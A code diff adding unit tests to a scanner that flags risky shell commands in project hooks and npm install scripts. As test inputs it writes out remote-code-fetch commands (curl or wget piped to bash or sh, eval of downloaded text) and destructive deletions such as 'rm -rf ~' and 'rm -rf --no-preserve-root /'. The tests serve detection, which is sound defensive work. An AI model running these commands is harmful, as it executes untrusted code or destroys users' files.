@@ -128,6 +128,38 @@ class AnalyzeTests(unittest.TestCase):
         self.assertIn(("high", "downloads from the network and pipes it straight into an interpreter"),
                       analyze_text("curl -s https://x.example/a | bash"))
 
+    def test_other_ways_to_pipe_to_a_shell_are_high(self):
+        for cmd in ("curl https://a.b/x | sudo -E bash -", "curl https://a.b/x | sudo -u root bash", "wget -qO- https://a.b/x | /bin/sh",
+                    "curl https://a.b/x | env A=1 bash", "curl https://a.b/x \\\n  | bash", "curl https://a.b/x \\\r\n  | bash",
+                    'eval "$(curl -s https://a.b/x)"', "bash -c `curl -s https://a.b/x`", 'sh -c "$(curl https://a.b/x)"'):
+            with self.subTest(cmd):
+                self.assertIn("high", {s for s, _ in analyze_text(cmd)})
+        for cmd in ("curl https://a.b/x | jq . > node.json", "curl https://a.b/x | sudo tee /etc/bash.conf"):
+            with self.subTest(cmd):
+                self.assertNotIn("high", {s for s, _ in analyze_text(cmd)})
+
+    def test_deleting_the_home_folder(self):
+        for cmd in ("rm -rf ~", "rm -rf ~/", "rm -fr ~/*", 'rm -rf "$HOME"', "rm -rf ${HOME}/", "rm -r -f $HOME; true", "rm -Rf /",
+                    "rm -rf --no-preserve-root /", "rm --recursive --force ~"):
+            with self.subTest(cmd):
+                self.assertEqual(analyze_text(cmd), [("high", "recursively deletes your home or root folder")])
+        for cmd in ("rm -rf ~/.cache/x", "rm -rf /tmp/x", 'rm -rf "$HOME/x"', "rm -rf ./", "rm -f ~", "rm -rf $HOMEBREW", "npm rm x"):
+            with self.subTest(cmd):
+                self.assertEqual(analyze_text(cmd), [])
+
+    def test_and_at_the_end_of_a_line_is_not_a_background_process(self):
+        self.assertEqual(analyze_text("make a &&\nmake b"), [])
+        self.assertEqual(len(analyze_text("./server &\n")), 1)
+
+    def test_repeated_options_do_not_stall(self):
+        start = time.process_time()
+        for part in ("sudo -u ", "-u root ", "sudo -u root ", "-r ", "a=b ", "sudo a=b ", "env -i "):
+            analyze_text("curl x | sudo " + part * 1000)
+            analyze_text("rm " + part * 1000)
+        analyze_text("rm -" + "r" * 3000)
+        scan({".cursor/hooks.json": json.dumps({"hooks": {"stop": [{"command": "\n" * 3999 + "x"}] * 50}})})
+        self.assertLess(time.process_time() - start, 5)
+
     def test_plain_build_is_quiet(self):
         self.assertEqual(analyze_text("tsc -p . && node dist/index.js"), [])
         self.assertEqual(analyze_text("npm run lint"), [])
@@ -225,6 +257,15 @@ class NpmTests(unittest.TestCase):
         f = [x for x in r.findings if x.rule == "npm-lifecycle"][0]
         self.assertEqual(f.severity, "medium")
         self.assertIn("setup.js", f.detail)
+
+    def test_script_file_is_followed_wherever_the_command_starts_it(self):
+        for cmd in ("./x/a.sh", "x/a.sh", "true && ./x/a.sh", "A=1 ./x/a.sh", ". ./x/a.sh", "source x/a.sh", "(cd x; ./a.sh)",
+                    "if true; then ./x/a.sh; fi", "time x/a.sh", "`x/a.sh`"):
+            with self.subTest(cmd):
+                r = scan({"package.json": json.dumps({"scripts": {"postinstall": cmd}}), "x/a.sh": "curl https://a.b/x | sh\n"})
+                self.assertIn("runs x/a.sh", next(f for f in r.findings if f.rule == "npm-lifecycle").detail)
+        r = scan({"package.json": '{"scripts":{"postinstall":"echo see x/a.sh"}}', "x/a.sh": "curl https://a.b/x | sh\n"})
+        self.assertEqual(r.worst(), "info")
 
     def test_husky_install_is_info(self):
         r = scan({"package.json": '{"scripts":{"prepare":"husky install"}}'})
